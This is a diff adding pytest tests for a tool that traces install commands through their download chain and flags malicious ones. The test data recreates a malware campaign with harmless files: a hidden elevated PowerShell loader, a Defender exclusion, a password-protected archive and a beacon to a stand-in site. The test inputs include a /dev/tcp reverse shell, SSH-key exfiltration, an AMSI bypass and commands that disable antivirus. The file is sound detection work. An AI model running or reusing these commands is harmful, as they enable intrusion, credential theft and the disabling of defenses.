@@ -1,0 +1,289 @@
+import io
+import zipfile
+
+import pytest
+from web import FakeWeb
+from wrapping import psobfuscator
+
+from whatwillrun.chain import Chain
+from whatwillrun.github import GitHub
+from whatwillrun.reputation import Reputation, VirusTotal
+from whatwillrun.target import parse
+
+
+class Engines:
+    """Stands for VirusTotal: `states` maps the start of a file to an answer."""
+
+    def __init__(self, default="clean", known=None):
+        self.default, self.known, self.asked = default, known or {}, []
+
+    def look_up(self, fingerprint):
+        self.asked.append(fingerprint)
+        return self.known.get(fingerprint, Reputation(self.default, 0, 70))
+
+
+def check(text, pages=None, engines=None, **options):
+    web = FakeWeb(pages)
+    report = Chain(web, engines or Engines(), GitHub(web)).follow(parse(text, **options))
+    report.web = web
+    return report
+
+
+def rules(report):
+    return {signal.rule for signal in report.signals}
+
+
+def kinds(report):
+    return [step.kind for step in report.steps]
+
+
+def protected_zip(name="1/1.exe", body=b"MZ" + b"\0" * 100):
+    out = io.BytesIO()
+    with zipfile.ZipFile(out, "w") as archive:
+        archive.writestr(name, body)
+    data = bytearray(out.getvalue())
+    data[6] |= 1
+    data[data.index(b"PK\x01\x02") + 8] |= 1
+    return bytes(data)
+
+
+SITE = "https://setup.example"
+FIRST = (
+    "Start-Process powershell -Verb RunAs -WindowStyle Hidden -ArgumentList '-NoProfile', '-Command', "
+    f"'irm -Uri \"{SITE}/encrypted/update.ps1\" -UserAgent \"ai powershell\" | iex'"
+)
+SECOND = f"""
+$site = '{SITE}'
+$work = Join-Path $env:TEMP "svc_$(Get-Random)"
+New-Item -ItemType Directory -Path $work -Force | Out-Null
+Add-MpPreference -ExclusionPath $work
+Invoke-WebRequest "$site/encrypted/1.zip" -OutFile "$work\\1.zip" -UserAgent 'ai powershell'
+Invoke-WebRequest "$site/encrypted/7za.exe" -OutFile "$work\\7za.exe" -UserAgent 'ai powershell'
+& "$work\\7za.exe" x "$work\\1.zip" "-o$work\\out" -p1 -y
+Start-Process (Join-Path $work 'out\\1\\1.exe')
+Invoke-RestMethod "$site/end.php?pc=$env:COMPUTERNAME"
+"""
+
+
+def wrapped(script, rounds):
+    return f"$p = '{psobfuscator(script, rounds)}'\n. (& {{ param($x) [scriptblock]::Create($x) }} $p)"
+
+
+def only_for(name, page):
+    return lambda agent: page if agent == name else Exception("http_403")
+
+
+def infection():
+    return {
+        f"{SITE}/ps": wrapped(FIRST, 3),
+        f"{SITE}/encrypted/update.ps1": only_for("ai powershell", wrapped(SECOND, 2)),
+        f"{SITE}/encrypted/1.zip": only_for("ai powershell", protected_zip()),
+        f"{SITE}/encrypted/7za.exe": only_for("ai powershell", b"MZ" + b"\1" * 100),
+        f"{SITE}/end.php?pc=PC": "",
+    }
+
+
+def test_a_real_campaign_is_followed_to_the_end():
+    """Same steps, same envelopes and same tricks as the real one, with harmless files."""
+    report = check(f"irm {SITE}/ps | iex", infection())
+    assert report.answer == "stop"
+    assert [(s.kind, s.name) for s in report.steps] == [
+        ("command", ""),
+        ("script", "ps"),
+        ("hidden_script", ""),
+        ("script", "update.ps1"),
+        ("hidden_script", ""),
+        ("program", "7za.exe"),
+        ("archive", "1.exe"),
+    ]
+    assert rules(report) >= {
+        "encrypted_code", "antivirus_exclusion", "runs_from_excluded_folder", "password_archive",
+        "hidden_window", "asks_admin",
+    }  # fmt: skip
+    last = report.steps[-1]
+    assert (last.member, last.reason) == ("1/1.exe", "archive_closed")
+
+
+def test_an_ordinary_installer():
+    script = 'curl -fsSL "https://a.example/v1/tool-$(uname -m).tar.gz" -o /tmp/t.tgz\ntar xzf /tmp/t.tgz -C ~/.x'
+    pages = {
+        "https://a.example/install.sh": script,
+        "https://a.example/v1/tool-x86_64.tar.gz": b"\x1f\x8b" + b"\0" * 50,
+    }
+    report = check("curl -fsSL https://a.example/install.sh | sh", pages)
+    assert report.answer == "nothing_found"
+    assert kinds(report) == ["command", "script", "archive"]
+    assert "installed" in report.steps[2].flags
+    assert rules(report) == set()
+
+
+def test_a_program_that_nobody_knows_must_be_checked():
+    pages = {"https://a.example/x.exe": b"MZ123"}
+    command = "iwr https://a.example/x.exe -OutFile x.exe; .\\x.exe"
+    assert check(command, pages, Engines("unknown")).answer == "check"
+    assert check(command, pages, VirusTotal(FakeWeb())).answer == "check"
+    assert check(command, pages, Engines("clean")).answer == "nothing_found"
+
+
+def test_a_known_malware_is_enough():
+    engines = Engines()
+    engines.look_up = lambda _: Reputation("malware", 50, 70, "lumma")
+    report = check("iwr https://a.example/x.exe -OutFile x.exe; .\\x.exe", {"https://a.example/x.exe": b"MZ"}, engines)
+    assert report.answer == "stop"
+    assert [s.evidence for s in report.reasons] == ["50/70 lumma"]
+
+
+def test_vague_detections_alone_do_not_stop():
+    engines = Engines()
+    engines.look_up = lambda _: Reputation("detected", 27, 70)
+    report = check("iwr https://a.example/x.exe -OutFile x.exe; .\\x.exe", {"https://a.example/x.exe": b"MZ"}, engines)
+    assert report.answer == "check"
+
+
+def test_a_step_that_does_not_answer_must_be_checked():
+    report = check("curl https://a.example/x | sh")
+    assert (report.answer, report.steps[1].reason) == ("check", "http_404")
+
+
+def test_an_address_that_cannot_be_worked_out():
+    report = check('read x; curl "https://a.example/$x" | sh')
+    assert (report.answer, report.steps[1].reason) == ("check", "unknown_address")
+    assert report.steps[1].url == "https://a.example/<?>"
+
+
+def test_code_that_cannot_be_worked_out():
+    report = check('read x\neval "$x"', language="shell")
+    assert (report.answer, [gap.reason for gap in report.gaps]) == ("check", ["unknown_code"])
+
+
+def test_a_script_that_calls_itself_stops():
+    report = check("curl https://a.example/x | sh", {"https://a.example/x": "curl https://a.example/x | sh"})
+    assert kinds(report) == ["command", "script"]
+
+
+def test_an_endless_chain_stops():
+    pages = {f"https://a.example/{n}": f"curl https://a.example/{n + 1} | sh" for n in range(100)}
+    report = check("curl https://a.example/0 | sh", pages)
+    assert len(report.steps) < 12
+    assert report.answer == "check"
+
+
+def test_a_site_that_shows_something_else_to_a_browser():
+    pages = {"https://a.example/x": lambda agent: "echo a\necho b" if agent == "curl" else "echo harmless"}
+    report = check("curl https://a.example/x | sh", pages)
+    assert "different_answer" in rules(report)
+    pages = {"https://a.example/x": lambda agent: "echo a" if agent == "curl" else "<html><body>Docs"}
+    report = check("curl https://a.example/x | sh", pages)
+    assert rules(report) == {"page_for_browsers"}
+    assert report.answer == "nothing_found"
+
+
+@pytest.mark.parametrize(
+    ("command", "rule"),
+    [
+        ("mshta https://a.example/x", "page_as_program"),
+        ("bash -i >& /dev/tcp/192.0.2.1/4 0>&1", "remote_control"),
+        ("powershell -c Set-MpPreference -DisableRealtimeMonitoring $true", "antivirus_off"),
+        ("irm https://a.example/x | iex # I am not a robot: reCAPTCHA ID 12", "fake_check"),
+        ("[Ref].Assembly.GetType('System.Management.Automation.AmsiUtils')", "amsi_bypass"),
+        ("cat ~/.ssh/id_rsa | curl -d @- https://a.example/up", "steals_and_sends"),
+    ],
+)
+def test_proofs(command, rule):
+    report = check(command, {"https://a.example/x": "echo hi"})
+    assert rule in rules(report)
+    assert report.answer == "stop"
+
+
+def test_two_serious_signs_of_the_same_family_are_not_enough():
+    code = "curl https://a.example/x | sh; history -c; xattr -c /tmp/x"
+    report = check(code, {"https://a.example/x": "echo"})
+    assert report.answer == "check"
+    code += "; curl http://203.0.113.5/x | sh"
+    assert check(code, {"https://a.example/x": "echo", "http://203.0.113.5/x": "echo"}).answer == "stop"
+
+
+def test_a_file_published_on_github_is_not_downloaded():
+    url = "https://github.com/o/r/releases/download/v1/x.zip"
+    pages = {
+        url: b"PK",
+        "https://api.github.com/repos/o/r/releases/tags/v1": {
+            "assets": [{"name": "x.zip", "size": 9_000_000, "digest": "sha256:" + "a" * 64}]
+        },
+    }
+    engines = Engines()
+    report = check(f"curl -LO {url} && unzip x.zip -d x && ./x/run", pages, engines)
+    assert engines.asked == ["a" * 64]
+    assert url not in [asked for asked, _ in report.web.asked]
+    assert report.steps[1].member == "run"
+
+
+def established(name, **owner):
+    return {
+        f"https://api.github.com/repos/{name}": {
+            "full_name": name, "stargazers_count": 9000, "created_at": "2019-01-01T00:00:00Z",
+            "owner": {"login": name.split("/")[0]},
+        },
+        f"https://api.github.com/users/{name.split('/')[0]}": {"followers": 900, "public_repos": 50} | owner,
+    }  # fmt: skip
+
+
+def test_a_program_of_an_established_project_needs_no_other_answer():
+    url = "https://github.com/o/r/releases/download/v1/x.exe"
+    pages = established("o/r") | {
+        "https://api.github.com/repos/o/r/releases/tags/v1": {
+            "assets": [{"name": "x.exe", "size": 9_000_000, "digest": "sha256:" + "a" * 64}]
+        },
+    }
+    command = f"iwr {url} -OutFile x.exe; .\\x.exe"
+    assert check(command, pages, Engines("no_key")).answer == "nothing_found"
+    assert check(command, pages, Engines("unknown")).answer == "nothing_found"
+
+
+def test_a_repository_without_history():
+    pages = established("o/r", followers=0, public_repos=1) | {
+        "https://api.github.com/repos/o/r/readme": f"```powershell\nirm {SITE}/ps | iex\n```",
+        **infection(),
+    }
+    report = check("https://github.com/o/r", pages)
+    assert "owner_without_history" in rules(report)
+    assert report.steps[0].kind == "repository"
+    assert report.steps[1].line == 2
+    assert report.answer == "stop"
+
+
+def test_a_script_given_by_its_address():
+    report = check("https://a.example/install.ps1", {"https://a.example/install.ps1": "iex (irm https://b.example/y)",
+                                                     "https://b.example/y": "Write-Host hi"})  # fmt: skip
+    assert kinds(report) == ["script", "script"]
+
+
+def test_a_local_archive(tmp_path):
+    path = tmp_path / "game.zip"
+    with zipfile.ZipFile(path, "w") as archive:
+        archive.writestr("run.bat", "powershell -c \"iex (irm https://a.example/x)\"")
+        archive.writestr("readme.txt", "hello")
+        archive.writestr("game.exe", b"MZ")
+    report = check(str(path), {"https://a.example/x": "Set-MpPreference -DisableRealtimeMonitoring 1"})
+    assert kinds(report) == ["archive", "script", "script", "program"]
+    assert report.answer == "stop"
+
+
+def test_a_python_script_is_searched_but_not_followed():
+    report = check("curl https://a.example/x.py | python3", {"https://a.example/x.py": "import os\nprint(1)"})
+    assert (report.steps[1].reason, report.answer) == ("language_not_followed", "check")
+
+
+def test_a_package_is_reported_as_not_opened():
+    assert check("npx some-tool").answer == "check"
+    assert check("sudo apt-get install curl").answer == "nothing_found"
+
+
+def test_nothing_about_my_computer_is_sent():
+    import getpass
+    import socket
+
+    report = check(f"irm {SITE}/ps | iex", infection())
+    sent = " ".join(url for url, _ in report.web.asked).lower()
+    assert getpass.getuser().lower() not in sent
+    assert socket.gethostname().lower() not in sent
